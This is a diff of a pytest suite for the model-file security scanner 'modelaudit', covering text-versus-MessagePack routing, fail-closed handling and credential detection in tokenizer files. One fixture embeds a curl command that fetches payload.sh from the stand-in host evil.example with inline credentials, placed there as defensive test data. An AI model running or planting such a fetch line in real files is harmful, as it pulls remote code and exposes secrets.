@@ -2,7 +2,6 @@
 
 import bz2
 import gzip
-import io
 import json
 import lzma
 import os
@@ -15,6 +14,7 @@ import tempfile
 import zipfile
 from collections.abc import Callable
 from pathlib import Path
+from urllib.parse import urlsplit
 
 import pytest
 
@@ -23,12 +23,10 @@ from modelaudit.core import _is_huggingface_cache_file, determine_exit_code, sca
 from modelaudit.models import ModelAuditResultModel
 from modelaudit.utils.file import detection as file_detection
 from modelaudit.utils.file.detection import (
-    _CONTENT_ROUTE_TEXT_OWNER_COMPLETE_BYTES,
     FLAX_MSGPACK_STRUCTURE_READ_BYTES,
     JAX_JSON_CHECKPOINT_STRUCTURE_READ_BYTES,
     LLAMAFILE_ROUTE_SCAN_BYTES,
     LLAMAFILE_ROUTE_TAIL_SCAN_BYTES,
-    MXNET_SYMBOL_SIGNATURE_READ_BYTES,
     SAFETENSORS_ROUTING_HEADER_PARSE_BYTES,
 )
 from modelaudit.utils.file.filtering import _ZIP_MEMBER_SNIFF_LIMIT, should_skip_file
@@ -39,7 +37,12 @@ from tests.helpers import (
     prefix_mock_onnx_with_unknown_field,
     prefix_mock_onnx_with_unknown_group,
 )
-from tests.helpers.file_creators import SystemCommandPayload, write_sparse_safetensors_framing
+from tests.helpers.file_creators import (
+    SystemCommandPayload,
+    bert_vocab_payload,
+    bpe_merges_payload,
+    write_sparse_safetensors_framing,
+)
 from tests.helpers.file_creators import (
     build_line_broken_printable_utf8_ambiguous_binary_route as _build_line_broken_printable_utf8_ambiguous_binary_route,
 )
@@ -62,6 +65,8 @@ from tests.helpers.file_creators import (
 from tests.helpers.file_creators import (
     write_malicious_lightgbm as _write_malicious_lightgbm,
 )
+from tests.helpers.scanners import assert_incomplete_messagepack
+from tests.helpers.tar import add_tar_bytes
 from tests.helpers.tensorflow import _build_malicious_tf_savedmodel, build_malicious_tf_metagraph
 
 
@@ -78,64 +83,39 @@ def _write_minimal_safetensors(path: Path) -> None:
     path.write_bytes(struct.pack("<Q", len(metadata)) + metadata)
 
 
-def _bert_vocab_text() -> str:
-    tokens = ["[PAD]", "[UNK]", "[CLS]", "[SEP]", "[MASK]"]
-    tokens.extend(f"[unused{index}]" for index in range(2048))
-    tokens.extend(f"token_{index}" for index in range(2048))
-    return "\n".join(tokens) + "\n"
+def _tokenizer_vocab_with_basic_auth() -> bytes:
+    return bert_vocab_payload() + b"curl https://user:credential-secret@evil.example/payload.sh\n"
 
 
-def _bpe_merges_text(min_bytes: int = 3 * 1024 * 1024) -> str:
-    lines = ["#version: 0.2"]
-    total_bytes = len(lines[0]) + 1
-    index = 0
-    while total_bytes <= min_bytes:
-        line = f"token_{index % 8192} token_{(index * 17) % 8192}"
-        lines.append(line)
-        total_bytes += len(line) + 1
-        index += 1
-    return "\n".join(lines) + "\n"
+def _assert_incomplete_flax_file(report: ModelAuditResultModel, path: Path) -> None:
+    assert report.files_scanned == 1
+    assert report.scanner_names == ["flax_msgpack"]
+    assert_incomplete_messagepack(report, path, str(path))
 
 
-def _tokenizer_vocab_text_with_basic_auth(min_bytes: int = 3 * 1024 * 1024) -> str:
-    lines = [
-        "[PAD]",
-        "[UNK]",
-        "[CLS]",
-        "[SEP]",
-        "[MASK]",
-        "curl https://user:credential-secret@evil.example/payload.sh",
-    ]
-    total_bytes = sum(len(line) + 1 for line in lines)
-    index = 0
-    while total_bytes <= min_bytes:
-        line = f"token_{index}"
-        lines.append(line)
-        total_bytes += len(line) + 1
-        index += 1
-    return "\n".join(lines) + "\n"
+def _has_credential_finding(results: ModelAuditResultModel, location: str) -> bool:
+    for issue in results.issues:
+        if (
+            issue.location != location
+            or issue.rule_code != "S309"
+            or issue.details.get("contains_credentials") is not True
+        ):
+            continue
+        url = urlsplit(issue.details.get("url", ""))
+        if (url.scheme, url.hostname, url.port, url.path) == ("https", "evil.example", None, "/payload.sh"):
+            return True
+    return False
 
 
-def _has_evil_example_text_security_finding(results: ModelAuditResultModel, location: str) -> bool:
-    return any(
-        issue.location == location and "evil.example" in f"{issue.message} {issue.details}".lower()
-        for issue in results.issues
-    )
-
-
-def _large_model_card_text(min_bytes: int = 3 * 1024 * 1024) -> str:
-    lines = ["# Model Card"]
-    total_bytes = len(lines[0]) + 1
-    index = 0
-    while total_bytes <= min_bytes:
-        line = (
-            f"Documentation line {index} describes model usage, limits, evaluation notes, "
-            "and dataset provenance in complete UTF-8 prose."
-        )
-        lines.append(line)
-        total_bytes += len(line) + 1
-        index += 1
-    return "\n".join(lines) + "\n"
+def _write_text_archive(archive: Path, members: dict[str, bytes]) -> None:
+    if archive.suffix == ".zip":
+        with zipfile.ZipFile(archive, "w") as zip_archive:
+            for name, payload in members.items():
+                zip_archive.writestr(name, payload)
+    else:
+        with tarfile.open(archive, "w") as tar_archive:
+            for name, payload in members.items():
+                add_tar_bytes(tar_archive, name, payload)
 
 
 class TestDirectoryFileFiltering:
@@ -447,83 +427,37 @@ class TestDirectoryFileFiltering:
         assert determine_exit_code(results) == 1
         assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in results.issues)
 
-    @pytest.mark.parametrize(("filename", "line"), [("notes.txt", "Ġtoken token\n"), ("settings.conf", "token=olá\n")])
-    def test_large_plain_text_document_suffix_within_complete_text_bound_is_skipped(
-        self,
-        tmp_path: Path,
-        filename: str,
-        line: str,
-    ) -> None:
-        document = tmp_path / filename
-        document.write_text("#version: 0.2\n" + (line * 220_000), encoding="utf-8")
+    def test_plain_text_under_skipped_suffix_stays_skipped(self, tmp_path: Path) -> None:
+        (tmp_path / "notes.txt").write_text("ordinary project documentation\n", encoding="utf-8")
+        (tmp_path / "settings.conf").write_bytes(bpe_merges_payload())
 
-        assert (
-            2 * FLAX_MSGPACK_STRUCTURE_READ_BYTES < document.stat().st_size < _CONTENT_ROUTE_TEXT_OWNER_COMPLETE_BYTES
-        )
+        results = scan_model_directory_or_file(str(tmp_path), cache_enabled=False)
 
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
-
-        assert results["files_scanned"] == 0
-        assert "flax_msgpack" not in results.scanner_names
+        assert results.files_scanned == 0
 
     def test_oversized_plain_text_document_suffix_fails_closed_in_directory_scan(self, tmp_path: Path) -> None:
         document = tmp_path / "notes.txt"
-        document.write_bytes(b"a" * (_CONTENT_ROUTE_TEXT_OWNER_COMPLETE_BYTES + 1))
+        document.write_bytes(bpe_merges_payload().ljust(10 * 1024 * 1024 + 1))
 
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
+        results = scan_model_directory_or_file(str(tmp_path), cache_enabled=False)
 
-        assert results["files_scanned"] == 1
-        assert "flax_msgpack" in results.scanner_names
-        assert determine_exit_code(results) == 2
+        _assert_incomplete_flax_file(results, document)
 
-    def test_small_plain_text_document_remains_skipped_in_directory_scan(self, tmp_path: Path) -> None:
-        document = tmp_path / "notes.txt"
-        document.write_text("ordinary project documentation\n", encoding="utf-8")
+    def test_large_model_card_bypasses_directory_text_skip(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        monkeypatch.setattr(file_detection, "_CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES", 16 * 1024)
+        monkeypatch.setattr(file_detection, "FLAX_MSGPACK_STRUCTURE_READ_BYTES", 8 * 1024)
+        card = tmp_path / "model_card.txt"
+        line = "Training text like café.\n".encode()
+        card.write_bytes(b"# Model Card\n" + line * 4097)
 
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
+        results = scan_model_directory_or_file(str(tmp_path), cache_enabled=False)
 
-        assert results["files_scanned"] == 0
-        assert "flax_msgpack" not in results.scanner_names
-
-    def test_multilingual_readme_stays_on_text_route(self, tmp_path: Path) -> None:
-        readme = tmp_path / "README.md"
-        readme.write_text(
-            "# Model Card\n"
-            + ("This multilingual README includes こんにちは, café, naïve, résumé, and 😀 examples.\n" * 256),
-            encoding="utf-8",
-        )
-
-        assert file_detection.detect_file_format_from_magic(str(readme)) == "unknown"
-        assert file_detection.detect_file_format_for_skip_filter(str(readme)) == "unknown"
-        assert file_detection.detect_file_format(str(readme)) == "unknown"
-
-        results = scan_model_directory_or_file(str(readme), cache_scan_results=False)
-
-        assert results.files_scanned == 1
         assert results.scanner_names == ["text"]
         assert determine_exit_code(results) == 0
-        metadata = results.file_metadata[str(readme)].model_dump(mode="python")
+        metadata = results.file_metadata[str(card)].model_dump(mode="python")
         assert metadata["scanner_dependency_ids"] == ["text"]
-        assert "flax_msgpack_routing_incomplete" not in metadata.get("scan_outcome_reasons", [])
-        assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
-
-    @pytest.mark.parametrize("filename", ["README.md", "README.rst", "model_card.txt"])
-    def test_large_declared_documentation_stays_on_text_route(self, tmp_path: Path, filename: str) -> None:
-        readme = tmp_path / filename
-        readme.write_text(_large_model_card_text(), encoding="utf-8")
-
-        assert readme.stat().st_size > file_detection._CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES
-        assert readme.stat().st_size < file_detection._CONTENT_ROUTE_DECLARED_TEXT_FAST_PATH_BYTES
-
-        results = scan_model_directory_or_file(str(readme), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["text"]
-        assert determine_exit_code(results) == 0
-        metadata = results.file_metadata[str(readme)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["text"]
-        assert "flax_msgpack_routing_incomplete" not in metadata.get("scan_outcome_reasons", [])
-        assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
 
     def test_binary_polyglot_readme_still_scans_as_flax(self, tmp_path: Path) -> None:
         msgpack = pytest.importorskip("msgpack")
@@ -540,33 +474,35 @@ class TestDirectoryFileFiltering:
         assert determine_exit_code(results) == 1
         assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in results.issues)
 
-    def test_ambiguous_binary_readme_fails_closed_as_flax(self, tmp_path: Path) -> None:
-        readme = tmp_path / "README.md"
-        readme.write_bytes(b"\xc0" * (FLAX_MSGPACK_STRUCTURE_READ_BYTES + 2))
+    @pytest.mark.parametrize(
+        ("filename", "pattern"),
+        [
+            ("notes.md", b"\xc0"),
+            ("README.md", b"\xc0"),
+            ("README.md", b"\xc2\xa0"),
+            ("merges.txt", b"\x00"),
+            ("merges.txt", b"A\xc2\x80"),
+        ],
+        ids=["plain-doc", "binary-readme", "nbsp-readme", "null-merges", "control-merges"],
+    )
+    def test_ambiguous_text_assets_report_incomplete_flax_coverage(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, filename: str, pattern: bytes
+    ) -> None:
+        monkeypatch.setattr(file_detection, "FLAX_MSGPACK_STRUCTURE_READ_BYTES", 8192)
+        monkeypatch.setattr(file_detection, "_FLAX_MSGPACK_PROBE_MAX_INLINE_SCALARS", 8192)
+        path = tmp_path / filename
+        path.write_bytes(pattern * 8193)
+        target = path if filename == "README.md" else tmp_path
 
-        results = scan_model_directory_or_file(str(readme), cache_scan_results=False)
+        assert file_detection.detect_file_format_from_magic(str(path)) == "flax_msgpack"
+        assert file_detection.detect_file_format_for_skip_filter(str(path)) == "flax_msgpack"
+        results = scan_model_directory_or_file(str(target), cache_enabled=False)
 
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["flax_msgpack"]
-        assert determine_exit_code(results) == 2
-        metadata = results.file_metadata[str(readme)].model_dump(mode="python")
-        assert "flax_msgpack_routing_incomplete" in metadata["scan_outcome_reasons"]
-
-    def test_utf8_scalar_readme_fails_closed_as_flax(self, tmp_path: Path) -> None:
-        readme = tmp_path / "README.md"
-        readme.write_bytes(b"\xc2\xa0" * ((FLAX_MSGPACK_STRUCTURE_READ_BYTES // 2) + 1))
-
-        results = scan_model_directory_or_file(str(readme), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["flax_msgpack"]
-        assert determine_exit_code(results) == 2
-        metadata = results.file_metadata[str(readme)].model_dump(mode="python")
-        assert "flax_msgpack_routing_incomplete" in metadata["scan_outcome_reasons"]
+        _assert_incomplete_flax_file(results, path)
 
     def test_direct_vocabulary_text_stays_on_text_route(self, tmp_path: Path) -> None:
         vocab = tmp_path / "vocab.txt"
-        vocab.write_text(_bert_vocab_text(), encoding="utf-8")
+        vocab.write_bytes(bert_vocab_payload())
 
         results = scan_model_directory_or_file(str(vocab), cache_scan_results=False)
 
@@ -613,208 +549,60 @@ class TestDirectoryFileFiltering:
             for issue in results.issues
         )
 
-    def test_large_merges_text_stays_on_text_route_in_directory_scan(self, tmp_path: Path) -> None:
+    def test_directory_selects_declared_tokenizer_text_files(self, tmp_path: Path) -> None:
         merges = tmp_path / "merges.txt"
-        merges.write_text(_bpe_merges_text(), encoding="utf-8")
+        merges.write_bytes(bpe_merges_payload())
+        vocabularies = [tmp_path / "tokenizer_vocab.txt", tmp_path / "tokenizer-vocab.txt"]
+        for vocab in vocabularies:
+            vocab.write_bytes(_tokenizer_vocab_with_basic_auth())
 
-        assert merges.stat().st_size > file_detection._CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES
+        results = scan_model_directory_or_file(str(tmp_path), cache_enabled=False)
 
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["text"]
-        assert determine_exit_code(results) == 0
-        metadata = results.file_metadata[str(merges)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["text"]
-        assert "flax_msgpack_routing_incomplete" not in metadata.get("scan_outcome_reasons", [])
-        assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
-
-    @pytest.mark.parametrize("filename", ["tokenizer_vocab.txt", "tokenizer-vocab.txt"])
-    def test_large_tokenizer_vocab_alias_scans_text_security_in_directory_scan(
-        self,
-        tmp_path: Path,
-        filename: str,
-    ) -> None:
-        vocab = tmp_path / filename
-        vocab.write_text(_tokenizer_vocab_text_with_basic_auth(), encoding="utf-8")
-
-        assert vocab.stat().st_size > file_detection._CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES
-
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
-
-        assert results.files_scanned == 1
+        assert results.files_scanned == 3
         assert results.scanner_names == ["text"]
         assert determine_exit_code(results) == 1
-        metadata = results.file_metadata[str(vocab)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["text"]
-        assert _has_evil_example_text_security_finding(results, str(vocab))
+        for vocab in vocabularies:
+            assert _has_credential_finding(results, str(vocab))
+        assert not any(issue.location == str(merges) for issue in results.issues)
 
-    def test_large_merges_text_stays_on_text_route_inside_zip_member(self, tmp_path: Path) -> None:
-        payload = _bpe_merges_text().encode("utf-8")
-        archive = tmp_path / "tokenizer.zip"
-        with zipfile.ZipFile(archive, "w") as zip_archive:
-            zip_archive.writestr("tokenizer/merges.txt", payload)
+    @pytest.mark.parametrize(("kind", "card"), [("zip", "README.md"), ("tar", "model_card.txt")])
+    def test_archive_preserves_declared_text_routes(self, tmp_path: Path, kind: str, card: str) -> None:
+        members = {
+            "tokenizer/merges.txt": bpe_merges_payload(),
+            f"docs/{card}": "# Model Card\nTraining examples include こんにちは, café and 😀.\n".encode(),
+        }
+        archive = tmp_path / f"model.{kind}"
+        _write_text_archive(archive, members)
 
         results = scan_model_directory_or_file(str(archive), cache_scan_results=False)
 
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["zip"]
         assert determine_exit_code(results) == 0
         metadata = results.file_metadata[str(archive)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["zip", "text"]
+        assert metadata["scanner_dependency_ids"] == [kind, "text"]
         assert metadata["contents"] == [
-            {"path": f"{archive}:tokenizer/merges.txt", "type": "text", "size": len(payload)}
+            {"path": f"{archive}:{name}", "type": "text", "size": len(payload)} for name, payload in members.items()
         ]
-        assert "flax_msgpack_routing_incomplete" not in metadata.get("scan_outcome_reasons", [])
-        assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
 
-    @pytest.mark.parametrize("filename", ["tokenizer_vocab.txt", "tokenizer-vocab.txt"])
-    def test_large_tokenizer_vocab_alias_scans_text_security_inside_zip_member(
-        self,
-        tmp_path: Path,
-        filename: str,
-    ) -> None:
-        payload = _tokenizer_vocab_text_with_basic_auth().encode("utf-8")
-        archive = tmp_path / "tokenizer.zip"
-        member_name = f"tokenizer/{filename}"
-        with zipfile.ZipFile(archive, "w") as zip_archive:
-            zip_archive.writestr(member_name, payload)
-
-        assert len(payload) > file_detection._CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES
+    @pytest.mark.parametrize(("kind", "alias"), [("zip", "tokenizer_vocab.txt"), ("tar", "tokenizer-vocab.txt")])
+    def test_archive_scans_tokenizer_vocab_for_credentials(self, tmp_path: Path, kind: str, alias: str) -> None:
+        archive = tmp_path / f"model.{kind}"
+        name = f"tokenizer/{alias}"
+        payload = _tokenizer_vocab_with_basic_auth()
+        _write_text_archive(archive, {name: payload})
 
         results = scan_model_directory_or_file(str(archive), cache_scan_results=False)
 
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["zip"]
         assert determine_exit_code(results) == 1
         metadata = results.file_metadata[str(archive)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["zip", "text"]
-        assert metadata["contents"] == [{"path": f"{archive}:{member_name}", "type": "text", "size": len(payload)}]
-        assert _has_evil_example_text_security_finding(results, f"{archive}:{member_name}")
-
-    def test_large_merges_text_stays_on_text_route_inside_tar_member(self, tmp_path: Path) -> None:
-        payload = _bpe_merges_text().encode("utf-8")
-        archive = tmp_path / "tokenizer.tar"
-        member = tarfile.TarInfo("tokenizer/merges.txt")
-        member.size = len(payload)
-        with tarfile.open(archive, "w") as tar_archive:
-            tar_archive.addfile(member, io.BytesIO(payload))
-
-        results = scan_model_directory_or_file(str(archive), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["tar"]
-        assert determine_exit_code(results) == 0
-        metadata = results.file_metadata[str(archive)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["tar", "text"]
-        assert metadata["contents"] == [
-            {"path": f"{archive}:tokenizer/merges.txt", "type": "text", "size": len(payload)}
-        ]
-        assert "flax_msgpack_routing_incomplete" not in metadata.get("scan_outcome_reasons", [])
-        assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
-
-    @pytest.mark.parametrize("filename", ["tokenizer_vocab.txt", "tokenizer-vocab.txt"])
-    def test_large_tokenizer_vocab_alias_scans_text_security_inside_tar_member(
-        self,
-        tmp_path: Path,
-        filename: str,
-    ) -> None:
-        payload = _tokenizer_vocab_text_with_basic_auth().encode("utf-8")
-        archive = tmp_path / "tokenizer.tar"
-        member_name = f"tokenizer/{filename}"
-        member = tarfile.TarInfo(member_name)
-        member.size = len(payload)
-        with tarfile.open(archive, "w") as tar_archive:
-            tar_archive.addfile(member, io.BytesIO(payload))
-
-        assert len(payload) > file_detection._CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES
-
-        results = scan_model_directory_or_file(str(archive), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["tar"]
-        assert determine_exit_code(results) == 1
-        metadata = results.file_metadata[str(archive)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["tar", "text"]
-        assert metadata["contents"] == [{"path": f"{archive}:{member_name}", "type": "text", "size": len(payload)}]
-        assert _has_evil_example_text_security_finding(results, f"{archive}:{member_name}")
-
-    def test_large_nested_readme_stays_on_text_route_inside_zip_member(self, tmp_path: Path) -> None:
-        payload = _large_model_card_text().encode("utf-8")
-        archive = tmp_path / "docs.zip"
-        with zipfile.ZipFile(archive, "w") as zip_archive:
-            zip_archive.writestr("nested/README.md", payload)
-
-        assert len(payload) > file_detection._CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES
-        assert len(payload) < file_detection._CONTENT_ROUTE_DECLARED_TEXT_FAST_PATH_BYTES
-
-        results = scan_model_directory_or_file(str(archive), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["zip"]
-        assert determine_exit_code(results) == 0
-        metadata = results.file_metadata[str(archive)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["zip", "text"]
-        assert metadata["contents"] == [{"path": f"{archive}:nested/README.md", "type": "text", "size": len(payload)}]
-        assert "flax_msgpack_routing_incomplete" not in metadata.get("scan_outcome_reasons", [])
-        assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
-
-    def test_large_nested_model_card_stays_on_text_route_inside_tar_member(self, tmp_path: Path) -> None:
-        payload = _large_model_card_text().encode("utf-8")
-        archive = tmp_path / "docs.tar"
-        member = tarfile.TarInfo("nested/model_card.txt")
-        member.size = len(payload)
-        with tarfile.open(archive, "w") as tar_archive:
-            tar_archive.addfile(member, io.BytesIO(payload))
-
-        assert len(payload) > file_detection._CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES
-        assert len(payload) < file_detection._CONTENT_ROUTE_DECLARED_TEXT_FAST_PATH_BYTES
-
-        results = scan_model_directory_or_file(str(archive), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["tar"]
-        assert determine_exit_code(results) == 0
-        metadata = results.file_metadata[str(archive)].model_dump(mode="python")
-        assert metadata["scanner_dependency_ids"] == ["tar", "text"]
-        assert metadata["contents"] == [
-            {"path": f"{archive}:nested/model_card.txt", "type": "text", "size": len(payload)}
-        ]
-        assert "flax_msgpack_routing_incomplete" not in metadata.get("scan_outcome_reasons", [])
-        assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
-
-    def test_binary_merges_still_fails_closed_as_flax_in_directory_scan(self, tmp_path: Path) -> None:
-        merges = tmp_path / "merges.txt"
-        merges.write_bytes(b"\x00" * (FLAX_MSGPACK_STRUCTURE_READ_BYTES + 2))
-
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["flax_msgpack"]
-        assert determine_exit_code(results) == 2
-        metadata = results.file_metadata[str(merges)].model_dump(mode="python")
-        assert "flax_msgpack_routing_incomplete" in metadata["scan_outcome_reasons"]
-
-    def test_utf8_control_scalar_merges_still_fails_closed_as_flax_in_directory_scan(
-        self,
-        tmp_path: Path,
-    ) -> None:
-        merges = tmp_path / "merges.txt"
-        merges.write_bytes(b"A\xc2\x80" * ((FLAX_MSGPACK_STRUCTURE_READ_BYTES // 3) + 1))
-
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
-
-        assert results.files_scanned == 1
-        assert results.scanner_names == ["flax_msgpack"]
-        assert determine_exit_code(results) == 2
-        metadata = results.file_metadata[str(merges)].model_dump(mode="python")
-        assert "flax_msgpack_routing_incomplete" in metadata["scan_outcome_reasons"]
+        assert metadata["scanner_dependency_ids"] == [kind, "text"]
+        assert metadata["contents"] == [{"path": f"{archive}:{name}", "type": "text", "size": len(payload)}]
+        assert _has_credential_finding(results, f"{archive}:{name}")
 
     @pytest.mark.parametrize("filename", ["ambiguous.txt", "settings.conf"])
     @pytest.mark.parametrize(
         "prefix",
-        [b":", b": a\n", b"a:\n"],
-        ids=["colon-inline", "colon-space-value", "key-colon"],
+        [b" ", b":", b":\n", b": a\n", b"a:\n"],
+        ids=["space", "colon-inline", "colon-newline", "colon-space-value", "key-colon"],
     )
     def test_structure_prefixed_text_suffix_messagepack_candidate_is_scanned_in_directory(
         self,
@@ -825,12 +613,9 @@ class TestDirectoryFileFiltering:
         candidate = tmp_path / filename
         candidate.write_bytes(prefix + _build_printable_utf8_ambiguous_binary_route())
 
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
+        results = scan_model_directory_or_file(str(tmp_path), cache_enabled=False)
 
-        assert results["files_scanned"] == 1
-        assert "flax_msgpack" in results.scanner_names
-        assert determine_exit_code(results) == 2
-        assert any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
+        _assert_incomplete_flax_file(results, candidate)
 
     def test_key_prefixed_line_broken_text_suffix_messagepack_candidate_is_scanned_in_directory(
         self,
@@ -839,22 +624,25 @@ class TestDirectoryFileFiltering:
         candidate = tmp_path / "ambiguous.conf"
         candidate.write_bytes(b"key:\n" + _build_line_broken_printable_utf8_ambiguous_binary_route())
 
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
+        results = scan_model_directory_or_file(str(tmp_path), cache_enabled=False)
 
-        assert results["files_scanned"] == 1
-        assert "flax_msgpack" in results.scanner_names
-        assert determine_exit_code(results) == 2
-        assert any(check.name == "MessagePack Routing Analysis Incomplete" for check in results.checks)
+        _assert_incomplete_flax_file(results, candidate)
 
-    def test_large_json_array_under_skipped_suffix_is_scanned_fail_closed(self, tmp_path: Path) -> None:
-        json_array = tmp_path / "metadata.jpg"
-        json_array.write_bytes(b"[" + b"0," * ((MXNET_SYMBOL_SIGNATURE_READ_BYTES // 2) + 100) + b"0]")
+    def test_json_array_under_skipped_suffix_requires_visible_closing_bracket(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        monkeypatch.setattr(file_detection, "_CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES", 16 * 1024)
+        monkeypatch.setattr(file_detection, "MXNET_SYMBOL_SIGNATURE_READ_BYTES", 64 * 1024)
+        # Each UTF-8 word is also a MessagePack true marker and a nine-byte string.
+        # Without complete JSON the 4,097th string exhausts the Flax probe.
+        prefix = (b'["' + "éducation ".encode() * 4097 + b'"').ljust(64 * 1024)
+        (tmp_path / "within.jpg").write_bytes(prefix + b"]")
+        beyond = tmp_path / "beyond.jpg"
+        beyond.write_bytes(prefix + b" ]")
 
-        results = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
+        results = scan_model_directory_or_file(str(tmp_path), cache_enabled=False)
 
-        assert results["files_scanned"] == 1
-        assert "flax_msgpack" in results.scanner_names
-        assert determine_exit_code(results) == 2
+        _assert_incomplete_flax_file(results, beyond)
 
     @pytest.mark.parametrize("suffix", [".jpg", ".txt"])
     def test_scalar_padded_disguised_flax_stream_fails_closed_at_analysis_limit(
@@ -1311,21 +1099,24 @@ class TestDirectoryFileFiltering:
         assert results["files_scanned"] == 0
 
     def test_disguised_pmml_with_oversized_doctype_subset_fails_closed(self, tmp_path: Path) -> None:
-        """Incomplete oversized XML prologs should fail closed instead of guessing a model root."""
-        disguised_pmml = tmp_path / "payload.txt"
-        disguised_pmml.write_text(
-            "<?xml version='1.0'?><!DOCTYPE PMML [" + ("x" * ((1024 * 1024) + 64)) + "]><PMML version='4.4'></PMML>",
-            encoding="utf-8",
+        # End the 1 MiB probe inside a declaration, before the document root.
+        path = tmp_path / "payload.txt"
+        path.write_bytes(
+            b"<?xml version='1.0'?><!DOCTYPE PMML [<!ENTITY label '" + b"x" * (1024 * 1024) + b"'>]><PMML/>"
         )
 
-        results = scan_model_directory_or_file(str(tmp_path))
+        assert file_detection.detect_file_format_from_magic(str(path)) == "xml_model_inconclusive"
+        assert file_detection.detect_file_format_for_skip_filter(str(path)) == "xml_model_inconclusive"
+        report = scan_model_directory_or_file(str(tmp_path), cache_enabled=False)
 
-        assert results["files_scanned"] == 1
-        assert results["success"] is False
-        assert determine_exit_code(results) == 2
-        assert any(
-            "bounded probe ended before the first structural root element" in check.message for check in results.checks
-        )
+        assert report.files_scanned == 1
+        assert not report.success
+        assert determine_exit_code(report) == 2
+        assert report.file_metadata[str(path)]["operational_error_reason"] == "xml_model_routing_incomplete"
+        (check,) = [check for check in report.checks if check.name == "XML Model Routing"]
+        assert check.status.value == "failed"
+        assert check.location == str(path)
+        assert "bounded probe ended before the first structural root element" in check.message
 
     def test_rar_archive_returns_inconclusive_exit2(self, tmp_path: Path) -> None:
         """RAR archives should be recognized and fail closed instead of being skipped."""
